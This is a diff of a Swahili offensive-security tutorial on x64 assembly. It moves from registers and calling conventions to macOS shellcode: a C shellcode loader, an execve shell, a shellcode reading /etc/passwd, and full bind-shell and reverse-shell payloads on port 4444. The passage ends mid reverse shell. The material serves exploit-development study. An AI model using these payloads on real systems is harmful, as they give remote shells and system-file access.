@@ -1,75 +1,76 @@
-# Utangulizi wa x64
+# <span class="translation-source-anchor" id="introduction-to-x64"></span>Utangulizi wa x64
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## **Utangulizi wa x64**
+## <span class="translation-source-anchor" id="introduction-to-x64-1"></span>**Utangulizi wa x64**
 
-x64, pia inayojulikana kama x86-64, ni architecture ya processor ya 64-bit inayotumika zaidi katika kompyuta za desktop na server. Ikitokana na architecture ya x86 iliyotengenezwa na Intel na baadaye kupitishwa na AMD kwa jina AMD64, ndiyo architecture inayotumika zaidi katika kompyuta binafsi na server leo.
+x64, inayojulikana pia kama x86-64 au AMD64, ni upanuzi wa biti 64 wa usanifu wa seti ya maagizo ya x86. Bado inatumika sana katika kompyuta za mezani na seva, na ndiyo usanifu unaotumiwa na Mac zinazotumia Intel; Mac zinazotumia Apple silicon hutumia arm64 badala yake. Miongozo ya usanifu ya Intel inafafanua rejista, seti ya maagizo na modi za uendeshaji zilizofupishwa hapa chini. <sup>[[1]](#references)</sup>
 
-### **Registers**
+### <span class="translation-source-anchor" id="registers"></span>**Rejista**
 
-x64 inapanua architecture ya x86 kwa kuwa na **registers 16 za matumizi ya jumla** zinazoitwa `rax`, `rbx`, `rcx`, `rdx`, `rbp`, `rsp`, `rsi`, `rdi`, na `r8` hadi `r15`. Kila moja inaweza kuhifadhi thamani ya **64-bit** (byte 8). Registers hizi pia zina sub-registers za 32-bit, 16-bit, na 8-bit kwa ajili ya compatibility na kazi maalum.
+x64 hupanua usanifu wa x86, ikiwa na **rejista 16 za madhumuni ya jumla** zinazoitwa `rax`, `rbx`, `rcx`, `rdx`, `rbp`, `rsp`, `rsi`, `rdi`, na `r8` hadi `r15`. Kila mojawapo ya hizi inaweza kuhifadhi thamani ya **biti 64** (baiti 8). Rejista hizi pia zina rejista ndogo za biti 32, biti 16 na biti 8 kwa ajili ya uoanifu na kazi mahususi.
 
-1. **`rax`** - Kwa kawaida hutumika kwa **thamani za kurudisha** kutoka kwenye functions.
-2. **`rbx`** - Mara nyingi hutumika kama **base register** kwa operations za memory.
-3. **`rcx`** - Kwa kawaida hutumika kama **loop counter**.
-4. **`rdx`** - Hutumika katika majukumu mbalimbali, ikiwa ni pamoja na operations za extended arithmetic.
-5. **`rbp`** - **Base pointer** ya stack frame.
-6. **`rsp`** - **Stack pointer**, inayofuatilia sehemu ya juu ya stack.
-7. **`rsi`** na **`rdi`** - Hutumika kama indexes za **source** na **destination** katika operations za string/memory.
-8. **`r8`** hadi **`r15`** - Registers za ziada za matumizi ya jumla zilizoletwa katika x64.
+1. **`rax`** - Kwa kawaida hutumiwa kuhifadhi **thamani za urejeshaji** kutoka kwenye vitendaji.
+2. **`rbx`** - Mara nyingi hutumiwa kama **rejista ya msingi** kwa shughuli za kumbukumbu.
+3. **`rcx`** - Kwa kawaida hutumiwa kama **vihesabio vya mizunguko**.
+4. **`rdx`** - Hutumiwa kwa majukumu mbalimbali, yakiwemo shughuli za hesabu zilizopanuliwa.
+5. **`rbp`** - **Kielekezi cha msingi** cha fremu ya steki.
+6. **`rsp`** - **Kielekezi cha steki**, kinachofuatilia sehemu ya juu ya steki.
+7. **`rsi`** na **`rdi`** - Hutumika kwa indeksi za **chanzo** na **lengwa** katika shughuli za mfuatano wa herufi/kumbukumbu.
+8. **`r8`** hadi **`r15`** - Rejista za ziada za madhumuni ya jumla zilizoletwa katika x64.
 
-### **Calling Convention**
+### <span class="translation-source-anchor" id="calling-convention"></span>**Mkataba wa Wito**
 
-Calling convention ya x64 hutofautiana kati ya operating systems. Kwa mfano:
+Mkataba wa wito wa x64 hutofautiana baina ya mifumo ya uendeshaji. Kwa mfano:
 
-- **Windows**: **Parameters nne za kwanza** hupitishwa kwenye registers **`rcx`**, **`rdx`**, **`r8`**, na **`r9`**. Parameters zinazofuata husukumwa kwenye stack. Thamani ya kurudisha huwa katika **`rax`**.
-- **System V (hutumika kwa kawaida katika systems zinazofanana na UNIX)**: **Parameters sita za kwanza za integer au pointer** hupitishwa kwenye registers **`rdi`**, **`rsi`**, **`rdx`**, **`rcx`**, **`r8`**, na **`r9`**. Thamani ya kurudisha pia huwa katika **`rax`**.
+- **Windows**: **Vigezo vinne vya kwanza** hupitishwa kupitia rejista **`rcx`**, **`rdx`**, **`r8`**, na **`r9`**. Vigezo vinavyofuata husukumwa kwenye steki. Thamani ya urejeshaji huwekwa katika **`rax`**.
+- **System V (hutumika kwa kawaida katika mifumo inayofanana na UNIX)**: **Vigezo sita vya kwanza vya nambari kamili au vielekezi** hupitishwa kupitia rejista **`rdi`**, **`rsi`**, **`rdx`**, **`rcx`**, **`r8`**, na **`r9`**. Thamani ya urejeshaji pia huwekwa katika **`rax`**.
 
-Ikiwa function ina inputs zaidi ya sita, **zilizosalia zitapitishwa kwenye stack**. **RSP**, yaani stack pointer, lazima iwe **ime-aligniwa kwa 16 bytes**, kumaanisha kwamba address inayoielekeza lazima igawanyike kwa 16 bila salio kabla ya call yoyote kutokea. Hii inamaanisha kwamba kwa kawaida tunahitaji kuhakikisha kuwa RSP ime-aligniwa vizuri katika shellcode yetu kabla ya kufanya function call. Hata hivyo, kwa vitendo, system calls hufanya kazi mara nyingi hata kama sharti hili halijatimizwa.
+Ikiwa kitendaji kina zaidi ya ingizo sita, **zilizobaki zitapitishwa kupitia steki**. **RSP**, kielekezi cha steki, lazima kiwe **kimepangiliwa kwa baiti 16**; hii ina maana kwamba anwani inayoelekeza lazima igawanyike kwa 16 kabla ya wito wowote. Hii inamaanisha kwamba kwa kawaida tungehitaji kuhakikisha kuwa RSP imepangiliwa ipasavyo kwenye shellcode yetu kabla ya kuita kazi. Hata hivyo, kwa vitendo, miito ya mfumo hufanya kazi mara nyingi hata kama sharti hili halijatimizwa.
 
-### Calling Convention katika Swift
+### <span class="translation-source-anchor" id="calling-convention-in-swift"></span>Mkataba wa Wito katika Swift
 
-Swift ina **calling convention** yake inayoweza kupatikana kwenye [**https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#x86-64**](https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#x86-64)
+Swift ina **kanuni yake ya kuita** inayoweza kupatikana katika [**https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#x86-64**](https://github.com/apple/swift/blob/main/docs/ABI/CallConvSummary.rst#x86-64)
 
-### **Instructions za Kawaida**
+### <span class="translation-source-anchor" id="common-instructions"></span>**Maagizo ya Kawaida**
 
-Instructions za x64 zina seti pana, zikidumisha compatibility na instructions za awali za x86 na kuanzisha nyingine mpya.
+Maagizo ya x64 yana seti pana, inayodumisha uoanifu na maagizo ya awali ya x86 na kuanzisha maagizo mapya.
 
-- **`mov`**: **Husogeza** thamani kutoka kwenye **register** au **memory location** moja hadi nyingine.
-- Mfano: `mov rax, rbx` — Husogeza thamani kutoka `rbx` hadi `rax`.
-- **`push`** na **`pop`**: Husukuma au kutoa thamani kwenda/kutoka kwenye **stack**.
-- Mfano: `push rax` — Husukuma thamani iliyo katika `rax` kwenda kwenye stack.
-- Mfano: `pop rax` — Hutoa thamani ya juu ya stack na kuiweka katika `rax`.
-- **`add`** na **`sub`**: Operations za **kujumlisha** na **kutoa**.
-- Mfano: `add rax, rcx` — Huongeza thamani zilizo katika `rax` na `rcx` na kuhifadhi matokeo katika `rax`.
-- **`mul`** na **`div`**: Operations za **kuzidisha** na **kugawanya**. Kumbuka: hizi zina tabia maalum kuhusu matumizi ya operands.
-- **`call`** na **`ret`**: Hutumika **kuita** na **kurudi kutoka kwenye functions**.
-- **`int`**: Hutumika kuanzisha **interrupt** ya software. Kwa mfano, `int 0x80` ilitumika kwa system calls katika 32-bit x86 Linux.
-- **`cmp`**: **Hulinganisha** thamani mbili na kuweka flags za CPU kulingana na matokeo.
-- Mfano: `cmp rax, rdx` — Hulinganisha `rax` na `rdx`.
-- **`je`, `jne`, `jl`, `jge`, ...**: Instructions za **conditional jump** zinazobadilisha control flow kulingana na matokeo ya `cmp` au test iliyotangulia.
-- Mfano: Baada ya instruction ya `cmp rax, rdx`, `je label` — Hurukia `label` ikiwa `rax` ni sawa na `rdx`.
-- **`syscall`**: Hutumika kwa **system calls** katika baadhi ya systems za x64 (kama Unix za kisasa).
-- **`sysenter`**: Instruction iliyoboreshwa ya **system call** katika baadhi ya platforms.
+- **`mov`**: **Hamisha** thamani kutoka kwenye **rejista** moja au **eneo la kumbukumbu** hadi jingine.
+  - Mfano: `mov rax, rbx` — Huhamisha thamani kutoka `rbx` hadi `rax`.
+- **`push`** na **`pop`**: Sukuma au toa thamani kwenye/kutoka kwenye **rundo**.
+  - Mfano: `push rax` — Husukuma thamani iliyo katika `rax` kwenye rundo.
+  - Mfano: `pop rax` — Hutoa thamani iliyo juu kabisa kwenye rundo na kuiweka katika `rax`.
+- **`add`** na **`sub`**: Operesheni za **kujumlisha** na **kutoa** .
+  - Mfano: `add rax, rcx` — Hujumlisha thamani zilizo katika `rax` na `rcx`, na kuhifadhi matokeo katika `rax`.
+- **`mul`** na **`div`**: Operesheni za **kuzidisha** na **kugawanya** . Kumbuka: maagizo haya yana tabia mahususi kuhusu matumizi ya operandi.
+- **`call`** na **`ret`**: Hutumika **kuita** na **kurudi kutoka kwenye kazi**.
+- **`int`**: Hutumika kuanzisha **katizaji** ya programu. Kwa mfano, `int 0x80` ilitumika kwa miito ya mfumo katika Linux ya x86 ya biti 32.
+- **`cmp`**: **Linganisha** thamani mbili na kuweka alama za CPU kulingana na matokeo.
+  - Mfano: `cmp rax, rdx` — Hulinganisha `rax` na `rdx`.
+- **`je`, `jne`, `jl`, `jge`, ...**: Maagizo ya **kuruka kwa masharti** yanayobadilisha mtiririko wa udhibiti kulingana na matokeo ya `cmp` au jaribio lililotangulia.
+  - Mfano: Baada ya agizo la `cmp rax, rdx`, `je label` — Huruka hadi `label` ikiwa `rax` ni sawa na `rdx`.
+- **`syscall`**: Hutumika kwa **miito ya mfumo** katika baadhi ya mifumo ya x64 (kama Unix za kisasa).
+- **`sysenter`**: Agizo lililoboreshwa la **mwito wa mfumo** katika baadhi ya mifumo.
 
-### **Function Prologue**
+### <span class="translation-source-anchor" id="function-prologue"></span>**Utangulizi wa Kazi**
 
-1. **Sukuma base pointer ya zamani**: `push rbp` (huhifadhi base pointer ya caller)
-2. **Hamisha stack pointer ya sasa hadi kwenye base pointer**: `mov rbp, rsp` (huandaa base pointer mpya kwa ajili ya function ya sasa)
-3. **Tenga nafasi kwenye stack kwa ajili ya local variables**: `sub rsp, <size>` (ambapo `<size>` ni idadi ya bytes inayohitajika)
+1. **Hifadhi pointer ya zamani ya msingi kwenye stack**: `push rbp` (huhifadhi pointer ya msingi ya mwitoji)
+2. **Hamisha pointer ya sasa ya stack kwenye pointer ya msingi**: `mov rbp, rsp` (huweka pointer mpya ya msingi kwa ajili ya chaguo la kukokotoa la sasa)
+3. **Tenga nafasi kwenye stack kwa ajili ya vigeu vya ndani**: `sub rsp, <size>` (ambapo `<size>` ni idadi ya baiti zinazohitajika)
 
-### **Function Epilogue**
+### <span class="translation-source-anchor" id="function-epilogue"></span>**Hitimisho la Kazi**
 
-1. **Hamisha base pointer ya sasa hadi kwenye stack pointer**: `mov rsp, rbp` (huondoa local variables)
-2. **Toa base pointer ya zamani kutoka kwenye stack**: `pop rbp` (hurejesha base pointer ya caller)
-3. **Rudi**: `ret` (hurejesha control kwa caller)
+1. **Hamisha pointer ya sasa ya msingi kwenye pointer ya stack**: `mov rsp, rbp` (huondoa mgao wa vigeu vya ndani)
+2. **Ondoa pointer ya zamani ya msingi kutoka kwenye stack**: `pop rbp` (hurejesha pointer ya msingi ya mwitoji)
+3. **Rudi**: `ret` (hurejesha udhibiti kwa mwitoji)
 
 ## macOS
 
-### syscalls
+### <span class="translation-source-anchor" id="syscalls"></span>miito ya mfumo
 
-Kuna classes tofauti za syscalls, unaweza [**kuzipata hapa**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/osfmk/mach/i386/syscall_sw.h)**:**
+Kuna aina tofauti za miito ya mfumo; unaweza [**kuipata hapa**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/osfmk/mach/i386/syscall_sw.h)**:**
+
 ```c
 #define SYSCALL_CLASS_NONE	0	/* Invalid */
 #define SYSCALL_CLASS_MACH	1	/* Mach */
@@ -78,7 +79,9 @@ Kuna classes tofauti za syscalls, unaweza [**kuzipata hapa**](https://opensource
 #define SYSCALL_CLASS_DIAG	4	/* Diagnostics */
 #define SYSCALL_CLASS_IPC	5	/* Mach IPC */
 ```
-Kisha, unaweza kupata nambari ya kila syscall [**kwenye URL hii**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/bsd/kern/syscalls.master)**:**
+
+Kisha, unaweza kupata nambari ya kila mwito wa mfumo [**kwenye URL hii**](https://opensource.apple.com/source/xnu/xnu-1504.3.12/bsd/kern/syscalls.master)**:**
+
 ```c
 0	AUE_NULL	ALL	{ int nosys(void); }   { indirect syscall }
 1	AUE_EXIT	ALL	{ void exit(int rval); }
@@ -95,30 +98,36 @@ Kisha, unaweza kupata nambari ya kila syscall [**kwenye URL hii**](https://opens
 12	AUE_CHDIR	ALL	{ int chdir(user_addr_t path); }
 [...]
 ```
-Kwa hiyo, ili kuita syscall ya `open` (**5**) kutoka kwenye **Unix/BSD class**, unahitaji kuiongeza: `0x2000000`
 
-Kwa hiyo, nambari ya syscall ya kuita open itakuwa `0x2000005`
+Kwa hiyo, ili kuita mwito wa mfumo wa `open` (**5**) kutoka kwenye **darasa la Unix/BSD** , unahitaji kuongeza: `0x2000000`
 
-### Shellcodes
+Kwa hiyo, nambari ya mwito wa mfumo ya kuita open itakuwa `0x2000005`
 
-Ili ku-compile:
+### <span class="translation-source-anchor" id="shellcodes"></span>Misimbo ya shell
+
+Kukompili:
+
 ```bash
 nasm -f macho64 shell.asm -o shell.o
 ld -o shell shell.o -macosx_version_min 13.0 -lSystem -L /Library/Developer/CommandLineTools/SDKs/MacOSX.sdk/usr/lib
 ```
-Ili kutoa bytes:
+
+Kutoa baiti:
+
 ```bash
 # Code from https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/b729f716aaf24cbc8109e0d94681ccb84c0b0c9e/helper/extract.sh
 for c in $(objdump -d "shell.o" | grep -E '[0-9a-f]+:' | cut -f 1 | cut -d : -f 2) ; do
-echo -n '\\x'$c
+    echo -n '\\x'$c
 done
 
 # Another option
 otool -t shell.o | grep 00 | cut -f2 -d$'\t' | sed 's/ /\\x/g' | sed 's/^/\\x/g' | sed 's/\\x$//g'
 ```
+
 <details>
 
-<summary>C code ya kujaribu shellcode</summary>
+<summary>Msimbo wa C wa kujaribu shellcode</summary>
+
 ```c
 // code from https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/helper/loader.c
 // gcc loader.c -o loader
@@ -132,297 +141,312 @@ int (*sc)();
 char shellcode[] = "<INSERT SHELLCODE HERE>";
 
 int main(int argc, char **argv) {
-printf("[>] Shellcode Length: %zd Bytes\n", strlen(shellcode));
+    printf("[>] Shellcode Length: %zd Bytes\n", strlen(shellcode));
 
-void *ptr = mmap(0, 0x1000, PROT_WRITE | PROT_READ, MAP_ANON | MAP_PRIVATE | MAP_JIT, -1, 0);
+    void *ptr = mmap(0, 0x1000, PROT_WRITE | PROT_READ, MAP_ANON | MAP_PRIVATE | MAP_JIT, -1, 0);
 
-if (ptr == MAP_FAILED) {
-perror("mmap");
-exit(-1);
-}
-printf("[+] SUCCESS: mmap\n");
-printf("    |-> Return = %p\n", ptr);
+    if (ptr == MAP_FAILED) {
+        perror("mmap");
+        exit(-1);
+    }
+    printf("[+] SUCCESS: mmap\n");
+    printf("    |-> Return = %p\n", ptr);
 
-void *dst = memcpy(ptr, shellcode, sizeof(shellcode));
-printf("[+] SUCCESS: memcpy\n");
-printf("    |-> Return = %p\n", dst);
+    void *dst = memcpy(ptr, shellcode, sizeof(shellcode));
+    printf("[+] SUCCESS: memcpy\n");
+    printf("    |-> Return = %p\n", dst);
 
-int status = mprotect(ptr, 0x1000, PROT_EXEC | PROT_READ);
+    int status = mprotect(ptr, 0x1000, PROT_EXEC | PROT_READ);
 
-if (status == -1) {
-perror("mprotect");
-exit(-1);
-}
-printf("[+] SUCCESS: mprotect\n");
-printf("    |-> Return = %d\n", status);
+    if (status == -1) {
+        perror("mprotect");
+        exit(-1);
+    }
+    printf("[+] SUCCESS: mprotect\n");
+    printf("    |-> Return = %d\n", status);
 
-printf("[>] Trying to execute shellcode...\n");
+    printf("[>] Trying to execute shellcode...\n");
 
-sc = ptr;
-sc();
+    sc = ptr;
+    sc();
 
-return 0;
+    return 0;
 }
 ```
+
 </details>
 
-#### Shell
+#### <span class="translation-source-anchor" id="shell"></span>Ganda
 
-Imechukuliwa kutoka [**hapa**](https://github.com/daem0nc0re/macOS_ARM64_Shellcode/blob/master/shell.s) na imeelezwa.<sup>[[1]](#references)</sup>
+Mifano hii midogo ifuatayo inaita `execve` kwa kutumia kanuni ya miito ya mfumo ya macOS x86-64:
+
+Kwa utekelezaji unaolingana wa ARM64 na chanzo chake asilia cha shellcode, angalia [ukurasa wa assembly ya msingi ya ARM64](arm64-basic-assembly.md#shell).
 
 {{#tabs}}
 {{#tab name="with adr"}}
+
 ```armasm
 bits 64
 global _main
 _main:
-call    r_cmd64
-db '/bin/zsh', 0
+    call    r_cmd64
+    db '/bin/zsh', 0
 r_cmd64:                      ; the call placed a pointer to db (argv[2])
-pop     rdi               ; arg1 from the stack placed by the call to l_cmd64
-xor     rdx, rdx          ; store null arg3
-push    59                ; put 59 on the stack (execve syscall)
-pop     rax               ; pop it to RAX
-bts     rax, 25           ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
-syscall
+    pop     rdi               ; arg1 from the stack placed by the call to l_cmd64
+    xor     rdx, rdx          ; store null arg3
+    push    59                ; put 59 on the stack (execve syscall)
+    pop     rax               ; pop it to RAX
+    bts     rax, 25           ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
+    syscall
 ```
+
 {{#endtab}}
 
 {{#tab name="with stack"}}
+
 ```armasm
 bits 64
 global _main
 
 _main:
-xor     rdx, rdx          ; zero our RDX
-push    rdx               ; push NULL string terminator
-mov     rbx, '/bin/zsh'   ; move the path into RBX
-push    rbx               ; push the path, to the stack
-mov     rdi, rsp          ; store the stack pointer in RDI (arg1)
-push    59                ; put 59 on the stack (execve syscall)
-pop     rax               ; pop it to RAX
-bts     rax, 25           ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
-syscall
+    xor     rdx, rdx          ; zero our RDX
+    push    rdx               ; push NULL string terminator
+    mov     rbx, '/bin/zsh'   ; move the path into RBX
+    push    rbx               ; push the path, to the stack
+    mov     rdi, rsp          ; store the stack pointer in RDI (arg1)
+    push    59                ; put 59 on the stack (execve syscall)
+    pop     rax               ; pop it to RAX
+    bts     rax, 25           ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
+    syscall
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
-#### Soma kwa cat
+#### <span class="translation-source-anchor" id="read-with-cat"></span>Soma kwa kutumia cat
 
-Lengo ni kutekeleza `execve("/bin/cat", ["/bin/cat", "/etc/passwd"], NULL)`, hivyo argumenti ya pili (x1) ni array ya params (ambayo kwenye memory inamaanisha stack ya anwani).
+Lengo ni kutekeleza `execve("/bin/cat", ["/bin/cat", "/etc/passwd"], NULL)`, kwa hiyo hoja ya pili (x1) ni safu ya vigezo (ambavyo kwenye kumbukumbu ni orodha ya anwani).
+
 ```armasm
 bits 64
 section .text
 global _main
 
 _main:
-; Prepare the arguments for the execve syscall
-sub rsp, 40         ; Allocate space on the stack similar to `sub sp, sp, #48`
+    ; Prepare the arguments for the execve syscall
+    sub rsp, 40         ; Allocate space on the stack similar to `sub sp, sp, #48`
 
-lea rdi, [rel cat_path]   ; rdi will hold the address of "/bin/cat"
-lea rsi, [rel passwd_path] ; rsi will hold the address of "/etc/passwd"
+    lea rdi, [rel cat_path]   ; rdi will hold the address of "/bin/cat"
+    lea rsi, [rel passwd_path] ; rsi will hold the address of "/etc/passwd"
 
-; Create inside the stack the array of args: ["/bin/cat", "/etc/passwd"]
-push rsi   ; Add "/etc/passwd" to the stack (arg0)
-push rdi   ; Add "/bin/cat" to the stack (arg1)
+    ; Create inside the stack the array of args: ["/bin/cat", "/etc/passwd"]
+    push rsi   ; Add "/etc/passwd" to the stack (arg0)
+    push rdi   ; Add "/bin/cat" to the stack (arg1)
 
-; Set in the 2nd argument of exec the addr of the array
-mov rsi, rsp    ; argv=rsp - store RSP's value in RSI
+    ; Set in the 2nd argument of exec the addr of the array
+    mov rsi, rsp    ; argv=rsp - store RSP's value in RSI
 
-xor rdx, rdx    ; Clear rdx to hold NULL (no environment variables)
+    xor rdx, rdx    ; Clear rdx to hold NULL (no environment variables)
 
-push    59      ; put 59 on the stack (execve syscall)
-pop     rax     ; pop it to RAX
-bts     rax, 25 ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
-syscall         ; Make the syscall
+    push    59      ; put 59 on the stack (execve syscall)
+    pop     rax     ; pop it to RAX
+    bts     rax, 25 ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
+    syscall         ; Make the syscall
 
 section .data
 cat_path:      db "/bin/cat", 0
 passwd_path:   db "/etc/passwd", 0
 ```
-#### Tekeleza command kwa sh
+
+#### <span class="translation-source-anchor" id="invoke-command-with-sh"></span>Tekeleza amri ukitumia sh
+
 ```armasm
 bits 64
 section .text
 global _main
 
 _main:
-; Prepare the arguments for the execve syscall
-sub rsp, 32           ; Create space on the stack
+    ; Prepare the arguments for the execve syscall
+    sub rsp, 32           ; Create space on the stack
 
-; Argument array
-lea rdi, [rel touch_command]
-push rdi                      ; push &"touch /tmp/lalala"
-lea rdi, [rel sh_c_option]
-push rdi                      ; push &"-c"
-lea rdi, [rel sh_path]
-push rdi                      ; push &"/bin/sh"
+    ; Argument array
+    lea rdi, [rel touch_command]
+    push rdi                      ; push &"touch /tmp/lalala"
+    lea rdi, [rel sh_c_option]
+    push rdi                      ; push &"-c"
+    lea rdi, [rel sh_path]
+    push rdi                      ; push &"/bin/sh"
 
-; execve syscall
-mov rsi, rsp                  ; rsi = pointer to argument array
-xor rdx, rdx                  ; rdx = NULL (no env variables)
-push    59                    ; put 59 on the stack (execve syscall)
-pop     rax                   ; pop it to RAX
-bts     rax, 25               ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
-syscall
+    ; execve syscall
+    mov rsi, rsp                  ; rsi = pointer to argument array
+    xor rdx, rdx                  ; rdx = NULL (no env variables)
+    push    59                    ; put 59 on the stack (execve syscall)
+    pop     rax                   ; pop it to RAX
+    bts     rax, 25               ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
+    syscall
 
 _exit:
-xor rdi, rdi                  ; Exit status code 0
-push    1                     ; put 1 on the stack (exit syscall)
-pop     rax                   ; pop it to RAX
-bts     rax, 25               ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
-syscall
+    xor rdi, rdi                  ; Exit status code 0
+    push    1                     ; put 1 on the stack (exit syscall)
+    pop     rax                   ; pop it to RAX
+    bts     rax, 25               ; set the 25th bit to 1 (to add 0x2000000 without using null bytes)
+    syscall
 
 section .data
 sh_path:        db "/bin/sh", 0
 sh_c_option:    db "-c", 0
 touch_command:  db "touch /tmp/lalala", 0
 ```
-#### Bind shell
 
-Bind shell kutoka [https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html](https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html) kwenye **port 4444**<sup>[[2]](#references)</sup>.
+#### <span class="translation-source-anchor" id="bind-shell"></span>Shell ya kusikiliza
+
+Ganda ganda kutoka [https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html](https://packetstormsecurity.com/files/151731/macOS-TCP-4444-Bind-Shell-Null-Free-Shellcode.html) kwenye **mlango 4444**<sup>[[2]](#references)</sup>
+
 ```armasm
 section .text
 global _main
 _main:
-; socket(AF_INET4, SOCK_STREAM, IPPROTO_IP)
-xor  rdi, rdi
-mul  rdi
-mov  dil, 0x2
-xor  rsi, rsi
-mov  sil, 0x1
-mov  al, 0x2
-ror  rax, 0x28
-mov  r8, rax
-mov  al, 0x61
-syscall
+    ; socket(AF_INET4, SOCK_STREAM, IPPROTO_IP)
+    xor  rdi, rdi
+    mul  rdi
+    mov  dil, 0x2
+    xor  rsi, rsi
+    mov  sil, 0x1
+    mov  al, 0x2
+    ror  rax, 0x28
+    mov  r8, rax
+    mov  al, 0x61
+    syscall
 
-; struct sockaddr_in {
-;         __uint8_t       sin_len;
-;         sa_family_t     sin_family;
-;         in_port_t       sin_port;
-;         struct  in_addr sin_addr;
-;         char            sin_zero[8];
-; };
-mov  rsi, 0xffffffffa3eefdf0
-neg  rsi
-push rsi
-push rsp
-pop  rsi
+    ; struct sockaddr_in {
+    ;         __uint8_t       sin_len;
+    ;         sa_family_t     sin_family;
+    ;         in_port_t       sin_port;
+    ;         struct  in_addr sin_addr;
+    ;         char            sin_zero[8];
+    ; };
+    mov  rsi, 0xffffffffa3eefdf0
+    neg  rsi
+    push rsi
+    push rsp
+    pop  rsi
 
-; bind(host_sockid, &sockaddr, 16)
-mov  rdi, rax
-xor  dl, 0x10
-mov  rax, r8
-mov  al, 0x68
-syscall
+    ; bind(host_sockid, &sockaddr, 16)
+    mov  rdi, rax
+    xor  dl, 0x10
+    mov  rax, r8
+    mov  al, 0x68
+    syscall
 
-; listen(host_sockid, 2)
-xor  rsi, rsi
-mov  sil, 0x2
-mov  rax, r8
-mov  al, 0x6a
-syscall
+    ; listen(host_sockid, 2)
+    xor  rsi, rsi
+    mov  sil, 0x2
+    mov  rax, r8
+    mov  al, 0x6a
+    syscall
 
-; accept(host_sockid, 0, 0)
-xor  rsi, rsi
-xor  rdx, rdx
-mov  rax, r8
-mov  al, 0x1e
-syscall
+    ; accept(host_sockid, 0, 0)
+    xor  rsi, rsi
+    xor  rdx, rdx
+    mov  rax, r8
+    mov  al, 0x1e
+    syscall
 
-mov rdi, rax
-mov sil, 0x3
+    mov rdi, rax
+    mov sil, 0x3
 
 dup2:
-; dup2(client_sockid, 2)
-;   -> dup2(client_sockid, 1)
-;   -> dup2(client_sockid, 0)
-mov  rax, r8
-mov  al, 0x5a
-sub  sil, 1
-syscall
-test rsi, rsi
-jne  dup2
+    ; dup2(client_sockid, 2)
+    ;   -> dup2(client_sockid, 1)
+    ;   -> dup2(client_sockid, 0)
+    mov  rax, r8
+    mov  al, 0x5a
+    sub  sil, 1
+    syscall
+    test rsi, rsi
+    jne  dup2
 
-; execve("//bin/sh", 0, 0)
-push rsi
-mov  rdi, 0x68732f6e69622f2f
-push rdi
-push rsp
-pop  rdi
-mov  rax, r8
-mov  al, 0x3b
-syscall
+    ; execve("//bin/sh", 0, 0)
+    push rsi
+    mov  rdi, 0x68732f6e69622f2f
+    push rdi
+    push rsp
+    pop  rdi
+    mov  rax, r8
+    mov  al, 0x3b
+    syscall
 ```
-#### Reverse Shell
 
-Reverse shell kutoka [https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html](https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html). Reverse shell kwenda **127.0.0.1:4444**<sup>[[3]](#references)</sup>.
+#### <span class="translation-source-anchor" id="reverse-shell"></span>Ganda la kinyume
+
+Ganda la kinyume kutoka [https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html](https://packetstormsecurity.com/files/151727/macOS-127.0.0.1-4444-Reverse-Shell-Shellcode.html). Ganda la kinyume kwenda **127.0.0.1:4444**<sup>[[3]](#references)</sup>
+
 ```armasm
 section .text
 global _main
 _main:
-; socket(AF_INET4, SOCK_STREAM, IPPROTO_IP)
-xor  rdi, rdi
-mul  rdi
-mov  dil, 0x2
-xor  rsi, rsi
-mov  sil, 0x1
-mov  al, 0x2
-ror  rax, 0x28
-mov  r8, rax
-mov  al, 0x61
-syscall
+    ; socket(AF_INET4, SOCK_STREAM, IPPROTO_IP)
+    xor  rdi, rdi
+    mul  rdi
+    mov  dil, 0x2
+    xor  rsi, rsi
+    mov  sil, 0x1
+    mov  al, 0x2
+    ror  rax, 0x28
+    mov  r8, rax
+    mov  al, 0x61
+    syscall
 
-; struct sockaddr_in {
-;         __uint8_t       sin_len;
-;         sa_family_t     sin_family;
-;         in_port_t       sin_port;
-;         struct  in_addr sin_addr;
-;         char            sin_zero[8];
-; };
-mov  rsi, 0xfeffff80a3eefdf0
-neg  rsi
-push rsi
-push rsp
-pop  rsi
+    ; struct sockaddr_in {
+    ;         __uint8_t       sin_len;
+    ;         sa_family_t     sin_family;
+    ;         in_port_t       sin_port;
+    ;         struct  in_addr sin_addr;
+    ;         char            sin_zero[8];
+    ; };
+    mov  rsi, 0xfeffff80a3eefdf0
+    neg  rsi
+    push rsi
+    push rsp
+    pop  rsi
 
-; connect(sockid, &sockaddr, 16)
-mov  rdi, rax
-xor  dl, 0x10
-mov  rax, r8
-mov  al, 0x62
-syscall
+    ; connect(sockid, &sockaddr, 16)
+    mov  rdi, rax
+    xor  dl, 0x10
+    mov  rax, r8
+    mov  al, 0x62
+    syscall
 
-xor rsi, rsi
-mov sil, 0x3
+    xor rsi, rsi
+    mov sil, 0x3
 
 dup2:
-; dup2(sockid, 2)
-;   -> dup2(sockid, 1)
-;   -> dup2(sockid, 0)
-mov  rax, r8
-mov  al, 0x5a
-sub  sil, 1
-syscall
-test rsi, rsi
-jne  dup2
+    ; dup2(sockid, 2)
